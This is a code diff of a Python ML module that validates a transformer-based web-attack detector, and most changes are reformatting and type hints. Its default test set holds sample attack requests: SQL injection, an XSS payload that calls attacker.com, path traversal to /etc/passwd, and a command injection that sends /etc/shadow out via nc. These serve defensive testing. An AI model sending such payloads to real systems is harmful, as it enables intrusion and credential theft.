@@ -1,8 +1,9 @@
 import logging
 import os
+
 import numpy as np
-from scipy import stats
 import torch
+from scipy import stats
 from torch.utils.data import DataLoader, Dataset
 from transformers import (
     DataCollatorForLanguageModeling,
@@ -44,7 +45,7 @@ def calculate_ks_test(baseline: np.ndarray, current: np.ndarray) -> tuple[float,
 
 
 def detect_reconstruction_drift(
-    current_losses: list[float] | np.ndarray, baseline_features_path: str = None
+    current_losses: list[float] | np.ndarray, baseline_features_path: str | None = None
 ) -> dict:
     """Evaluate statistical drift between baseline training errors and recent production losses."""
     path = baseline_features_path or settings.train_features_path
@@ -104,24 +105,45 @@ class SimpleTextDataset(Dataset):
 
 def validate_candidate_model(
     checkpoint_dir: str,
-    benign_samples: list[str] = None,
-    attack_samples: list[str] = None,
+    benign_samples: list[str] | None = None,
+    attack_samples: list[str] | None = None,
 ) -> dict:
     """Quality gate: Assert candidate checkpoint maintains >98% accuracy and 0% false positives."""
     if not os.path.exists(checkpoint_dir):
         return {"passed": False, "reason": f"Checkpoint path {checkpoint_dir} does not exist"}
 
     default_benign = [
-        "<request_method> GET <request_path> /api/v1/products <request_headers> User-Agent: Mozilla/5.0 <request_body> ",
-        "<request_method> GET <request_path> /search?query=wireless+headphones <request_headers> Host: localhost <request_body> ",
-        "<request_method> POST <request_path> /api/v1/cart <request_headers> Content-Type: application/json <request_body> {\"item_id\": 42, \"qty\": 1}",
+        (
+            "<request_method> GET <request_path> /api/v1/products <request_headers> User-Agent: Mozilla/5.0"
+            " <request_body> "
+        ),
+        (
+            "<request_method> GET <request_path> /search?query=wireless+headphones <request_headers> Host: localhost"
+            " <request_body> "
+        ),
+        (
+            "<request_method> POST <request_path> /api/v1/cart <request_headers> Content-Type: application/json"
+            ' <request_body> {"item_id": 42, "qty": 1}'
+        ),
         "<request_method> GET <request_path> /app/index.html <request_headers> Accept: text/html <request_body> ",
     ]
     default_attacks = [
-        "<request_method> POST <request_path> /login <request_headers> Host: victim.com <request_body> query=admin' UNION SELECT 1, password FROM users--",
-        "<request_method> POST <request_path> /comment <request_headers> Host: victim.com <request_body> comment=<script>fetch('http://attacker.com/steal')</script>",
-        "<request_method> GET <request_path> /view?file=../../../../../../etc/passwd <request_headers> Host: victim.com <request_body> ",
-        "<request_method> POST <request_path> /exec <request_headers> Host: victim.com <request_body> cmd=; cat /etc/shadow | nc attacker.com 4444",
+        (
+            "<request_method> POST <request_path> /login <request_headers> Host: victim.com"
+            " <request_body> query=admin' UNION SELECT 1, password FROM users--"
+        ),
+        (
+            "<request_method> POST <request_path> /comment <request_headers> Host: victim.com"
+            " <request_body> comment=<script>fetch('http://attacker.com/steal')</script>"
+        ),
+        (
+            "<request_method> GET <request_path> /view?file=../../../../../../etc/passwd"
+            " <request_headers> Host: victim.com <request_body> "
+        ),
+        (
+            "<request_method> POST <request_path> /exec <request_headers> Host: victim.com"
+            " <request_body> cmd=; cat /etc/shadow | nc attacker.com 4444"
+        ),
     ]
 
     benign_suite = benign_samples or default_benign
@@ -164,8 +186,8 @@ def validate_candidate_model(
 
 def fine_tune_distilbert_mlm(
     corpus_texts: list[str],
-    base_checkpoint: str = None,
-    output_dir: str = None,
+    base_checkpoint: str | None = None,
+    output_dir: str | None = None,
     epochs: int = 3,
     batch_size: int = 8,
     lr: float = 2e-5,
